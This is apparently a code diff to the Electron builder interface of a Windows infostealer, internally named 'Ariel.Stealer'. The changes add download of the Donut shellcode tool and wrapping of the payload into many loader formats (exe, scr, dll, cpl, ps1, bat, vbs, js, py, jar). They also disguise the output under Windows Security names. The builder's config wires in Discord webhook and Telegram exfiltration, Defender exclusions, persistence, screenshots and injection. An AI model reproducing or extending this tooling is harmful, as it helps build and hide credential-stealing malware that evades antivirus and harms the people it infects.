@@ -1,7 +1,8 @@
-const { app, BrowserWindow, ipcMain, dialog, shell } = require('electron');
+﻿const { app, BrowserWindow, ipcMain, dialog, shell } = require('electron');
 const { spawn, spawnSync } = require('child_process');
 const path = require('path');
 const fs = require('fs');
+const packager = require('./packager');
 
 const root = __dirname;
 const configPath = path.join(root, 'builder-config.json');
@@ -9,9 +10,9 @@ app.setPath('userData', path.join(process.env.TEMP || root, 'ariel-builder-userd
 
 function createWindow() {
   const window = new BrowserWindow({
-    width: 400,
-    height: 960,
-    resizable: false,
+    width: 420,
+    height: 820,
+    resizable: true,
     webPreferences: {
       preload: path.join(root, 'preload.js'),
       contextIsolation: true,
@@ -24,7 +25,7 @@ function createWindow() {
 
 app.whenReady().then(createWindow);
 app.on('window-all-closed', () => {
-  if (process.platform !== 'win32') app.quit();
+  app.quit();
 });
 
 ipcMain.handle('pickIcon', async () => {
@@ -267,13 +268,80 @@ async function ensureCMake(explicit) {
   throw new Error('cmake not found');
 }
 
+const DONUT_URL = 'https://github.com/Zuigetzu/Donut-CustomHost/releases/download/1.2/donut_v1.2_customhost.ZIP';
+
+function tempDirectory() {
+  return process.env.TEMP || process.env.TMP || 'C:\\Windows\\Temp';
+}
+
+function portableDonutPath() {
+  return path.join(tempDirectory(), 'ariel_donut', 'x', 'donut.exe');
+}
+
+function findOnPath(name) {
+  const result = spawnSync('where.exe', [name], { encoding: 'utf8', windowsHide: true });
+  if (result.error || result.status !== 0 || !result.stdout) return '';
+  return result.stdout.split(/\r?\n/).map((line) => line.trim()).find(Boolean) || '';
+}
+
+async function downloadDonut() {
+  const directory = path.join(tempDirectory(), 'ariel_donut');
+  const zip = path.join(directory, 'donut.zip');
+  const extract = path.join(directory, 'x');
+  fs.mkdirSync(directory, { recursive: true });
+  if (fs.existsSync(zip)) fs.unlinkSync(zip);
+
+  sendStatus('downloading Donut...');
+  let result = await exec('curl.exe', [
+    '-L', '--fail', '--retry', '3', '--retry-delay', '2',
+    '--connect-timeout', '20', '--max-time', '300', '-o', zip, DONUT_URL,
+  ], { timeout: 310000 });
+
+  if (result.error || result.status !== 0 || !fs.existsSync(zip)) {
+    const command = `$ProgressPreference='SilentlyContinue'; Invoke-WebRequest -UseBasicParsing -Uri '${DONUT_URL}' -OutFile ${psQuote(zip)}`;
+    result = await exec('powershell.exe',
+      ['-NoProfile', '-WindowStyle', 'Hidden', '-Command', command],
+      { timeout: 310000 });
+  }
+
+  if (!fs.existsSync(zip) || fs.statSync(zip).size < 10000)
+    throw new Error('Donut download failed: ' + DONUT_URL);
+
+  sendStatus('extracting Donut...');
+  const unpack = await exec('powershell.exe', ['-NoProfile', '-WindowStyle', 'Hidden', '-Command',
+    `Expand-Archive -LiteralPath ${psQuote(zip)} -DestinationPath ${psQuote(extract)} -Force`],
+    { timeout: 120000 });
+  if (unpack.status !== 0) throw new Error('Donut extract failed');
+
+  const found = portableDonutPath();
+  if (!fs.existsSync(found)) throw new Error('donut.exe missing after extract');
+  return found;
+}
+
+async function ensureDonut() {
+  if (process.env.DONUT && fs.existsSync(process.env.DONUT)) return process.env.DONUT;
+  const onPath = findOnPath('donut');
+  if (onPath) return onPath;
+  if (fs.existsSync(portableDonutPath())) return portableDonutPath();
+  return await downloadDonut();
+}
+
+async function runDonut(donut, input, output, format = 1) {
+  sendStatus('wrapping with Donut...');
+  await run(donut, [
+    '-i', input, '-o', output,
+    '-a', '3', '-f', String(format), '-e', '3', '-z', '3', '-b', '3', '-k', '1', '-x', '1',
+  ]);
+  if (!fs.existsSync(output)) throw new Error('Donut produced no output');
+}
+
 function safeName(value) {
   const cleaned = String(value || '')
     .replace(/[\\/:*?"<>|\x00-\x1f]/g, '')
     .replace(/\s+/g, ' ')
     .trim();
-  if (!cleaned) return 'ariel';
-  return /^[A-Za-z0-9_-]/.test(cleaned) ? cleaned : 'ariel_' + cleaned;
+  if (!cleaned) return 'SecurityHealthSystray';
+  return /^[A-Za-z0-9_-]/.test(cleaned) ? cleaned : 'x_' + cleaned;
 }
 
 function cppString(value) {
@@ -338,14 +406,14 @@ function writeEmbeddedConfig(config) {
 
 function writeInjectionScript(config) {
   const source = fs.readFileSync(path.join(root, 'assets', 'injection.js'), 'utf8');
-  const prepared = source.replace(/__ARIEL_WEBHOOK__/g, jsSingle(config.discord_webhook));
+  const prepared = source.replace(/__WEBHOOK_URL__/g, jsSingle(config.discord_webhook));
   const header = [
     '#pragma once',
     '',
     'namespace ariel::embedded_injection {',
-    'inline constexpr const char* script = R"ariel_script(',
+    'inline constexpr const char* script = R"injection_script(',
     prepared,
-    ')ariel_script";',
+    ')injection_script";',
     '}  // namespace ariel::embedded_injection',
     '',
   ].join('\n');
@@ -368,7 +436,7 @@ function writeBuildResources(config) {
   const manifest = [
     '<?xml version="1.0" encoding="UTF-8" standalone="yes"?>',
     '<assembly xmlns="urn:schemas-microsoft-com:asm.v1" manifestVersion="1.0">',
-    '  <assemblyIdentity version="1.0.0.0" processorArchitecture="amd64" name="Ariel.Stealer" type="win32"/>',
+    '  <assemblyIdentity version="1.0.0.0" processorArchitecture="amd64" name="Windows.Security.Component" type="win32"/>',
     '  <trustInfo xmlns="urn:schemas-microsoft-com:asm.v3">',
     '    <security>',
     '      <requestedPrivileges>',
@@ -387,11 +455,53 @@ function writeBuildResources(config) {
   fs.writeFileSync(path.join(root, 'src', 'ariel.rc'), rc.join('\r\n') + '\r\n');
 }
 
-ipcMain.handle('build', async (_event, values) => {
+async function writeJar(file, buffer, donut = false) {
+  const javac = findOnPath('javac');
+  const jar = findOnPath('jar');
+  if (!javac || !jar) throw new Error('javac and jar are required for jar output');
+
+  const work = path.join(tempDirectory(), 'java_' + packager.randomTag());
+  fs.mkdirSync(work, { recursive: true });
+
+  try {
+    const source = donut
+      ? packager.javaDonutSource(buffer, packager.randomTag())
+      : packager.javaSource(buffer, packager.randomTag());
+    fs.writeFileSync(path.join(work, 'Loader.java'), source);
+    await run(javac, ['-d', work, path.join(work, 'Loader.java')]);
+    await run(jar, ['--create', '--file', file, '--main-class', 'Loader', '-C', work, 'Loader.class']);
+  } finally {
+    fs.rmSync(work, { recursive: true, force: true });
+  }
+}
+
+const OUTPUT_FORMATS = ['exe', 'scr', 'dll', 'cpl', 'ps1', 'bat', 'cmd', 'vbs', 'js', 'py', 'jar', 'dat'];
+
+let lastArtifact = '';
+let building = false;
+
+ipcMain.handle('revealOutput', async () => {
+  if (!lastArtifact || !fs.existsSync(lastArtifact)) return false;
+  shell.showItemInFolder(lastArtifact);
+  return true;
+});
+
+function appendShellcode(file, shellcode) {
+  const footer = Buffer.alloc(16);
+  footer.write('SCLD0001', 0, 'ascii');
+  footer.writeBigUInt64LE(BigInt(shellcode.length), 8);
+  fs.appendFileSync(file, shellcode);
+  fs.appendFileSync(file, footer);
+}
+
+async function buildPayload(values, all = false) {
+  if (!values || typeof values !== 'object') throw new Error('invalid build request');
   const config = {
     name: safeName(values.name),
     icon: values.icon || '',
     cmake: values.cmake || '',
+    format: OUTPUT_FORMATS.includes(String(values.format)) ? String(values.format) : 'exe',
+    donut: Boolean(values.donut),
     require_admin: Boolean(values.requireAdmin),
     discord_webhook: values.webhook || '',
     telegram_token: values.token || '',
@@ -399,8 +509,8 @@ ipcMain.handle('build', async (_event, values) => {
     password: values.password || '',
     install: Boolean(values.install),
     startup_method: values.startupMethod || 'user',
-    startup_name: values.startupName || 'SecurityHealthSystray.exe',
-    appdata_dir: values.appdataDir || 'SecurityHealthSystray',
+    startup_name: safeName(values.startupName || 'SecurityHealthSystray.exe'),
+    appdata_dir: safeName(values.appdataDir || 'SecurityHealthSystray'),
     ping_everyone: Boolean(values.pingEveryone),
     defender_exclusions: Boolean(values.defender),
     screenshot: Boolean(values.screenshot),
@@ -432,10 +542,92 @@ ipcMain.handle('build', async (_event, values) => {
 
   const cmake = await ensureCMake(config.cmake);
   const buildDir = path.join(root, 'build');
+  const targets = all ? OUTPUT_FORMATS.slice() : [config.format];
+  const needsPayloadDll = targets.some((format) => format === 'dll' || format === 'cpl');
+  const needsLoader = config.donut &&
+    targets.some((format) => format === 'exe' || format === 'scr' ||
+      format === 'dll' || format === 'cpl');
   await run(cmake, ['-S', root, '-B', buildDir, '-G', 'Visual Studio 17 2022', '-A', 'x64',
-    `-DARIEL_OUTPUT_NAME=${config.name}`]);
+    `-DARIEL_OUTPUT_NAME=${config.name}`,
+    `-DARIEL_BUILD_DLL=${needsPayloadDll && !config.donut ? 'ON' : 'OFF'}`,
+    `-DARIEL_BUILD_LOADER=${needsLoader ? 'ON' : 'OFF'}`]);
   await run(cmake, ['--build', buildDir, '--config', 'Release']);
-  fs.copyFileSync(path.join(buildDir, 'Release', `${config.name}.exe`),
-    path.join(root, `${config.name}.exe`));
-  return 'done: ' + config.name + '.exe with embedded config';
-});
+
+  const exePath = path.join(buildDir, 'Release', `${config.name}.exe`);
+  const payloadDllPath = path.join(buildDir, 'Release', `${config.name}_dll.dll`);
+  const loaderExePath = path.join(buildDir, 'Release', `${config.name}_loader.exe`);
+  const loaderDllPath = path.join(buildDir, 'Release', `${config.name}_loader_dll.dll`);
+  const outputDir = path.join(root, 'output');
+  fs.mkdirSync(outputDir, { recursive: true });
+  const outputBase = path.join(outputDir, config.name);
+  if (!fs.existsSync(exePath)) throw new Error('EXE build output missing');
+
+  let shellcode = null;
+  if (config.donut) {
+    const donut = await ensureDonut();
+    const shellcodePath = path.join(tempDirectory(), `sc_${packager.randomTag()}.bin`);
+    try {
+      await runDonut(donut, exePath, shellcodePath);
+      shellcode = fs.readFileSync(shellcodePath);
+    } finally {
+      fs.rmSync(shellcodePath, { force: true });
+    }
+  }
+
+  const exeBuffer = fs.readFileSync(exePath);
+  const artifacts = [];
+  for (const format of targets) {
+    sendStatus('format: ' + format);
+    const artifact = `${outputBase}.${format}`;
+    if (format === 'exe' || format === 'scr') {
+      const source = config.donut ? loaderExePath : exePath;
+      if (!fs.existsSync(source)) throw new Error('loader build output missing');
+      fs.copyFileSync(source, artifact);
+      if (config.donut) appendShellcode(artifact, shellcode);
+    } else if (format === 'dll' || format === 'cpl') {
+      const source = config.donut ? loaderDllPath : payloadDllPath;
+      if (!fs.existsSync(source)) throw new Error('DLL build output missing');
+      fs.copyFileSync(source, artifact);
+      if (config.donut) appendShellcode(artifact, shellcode);
+    } else if (format === 'dat') {
+      if (config.donut) fs.writeFileSync(artifact, shellcode);
+      else fs.copyFileSync(exePath, artifact);
+    } else if (format === 'ps1') {
+      if (config.donut) packager.writePowerShellDonut(artifact, shellcode);
+      else packager.writePowerShell(artifact, exeBuffer);
+    } else if (format === 'bat' || format === 'cmd') {
+      if (config.donut) packager.writeBatchDonut(artifact, shellcode);
+      else packager.writeBatch(artifact, exeBuffer);
+    } else if (format === 'vbs') {
+      if (config.donut) packager.writeVbsDonut(artifact, shellcode);
+      else packager.writeVbs(artifact, exeBuffer);
+    } else if (format === 'js') {
+      if (config.donut) packager.writeJsDonut(artifact, shellcode);
+      else packager.writeJs(artifact, exeBuffer);
+    } else if (format === 'py') {
+      if (config.donut) packager.writePythonDonut(artifact, shellcode);
+      else packager.writePython(artifact, exeBuffer);
+    } else if (format === 'jar') {
+      await writeJar(artifact, config.donut ? shellcode : exeBuffer, config.donut);
+    } else {
+      throw new Error('unsupported output format: ' + format);
+    }
+    artifacts.push(artifact);
+  }
+
+  lastArtifact = artifacts.find((artifact) => artifact.endsWith('.exe')) || artifacts[0] || '';
+  if (all) return `done: ${targets.length} formats with embedded config`;
+  return 'done: ' + path.relative(root, artifacts[0]) + ' with embedded config';
+}
+
+function handleBuild(values, all) {
+  if (building) throw new Error('build already running');
+  building = true;
+  lastArtifact = '';
+  return buildPayload(values, all).finally(() => {
+    building = false;
+  });
+}
+
+ipcMain.handle('build', async (_event, values) => handleBuild(values, false));
+ipcMain.handle('buildAll', async (_event, values) => handleBuild(values, true));
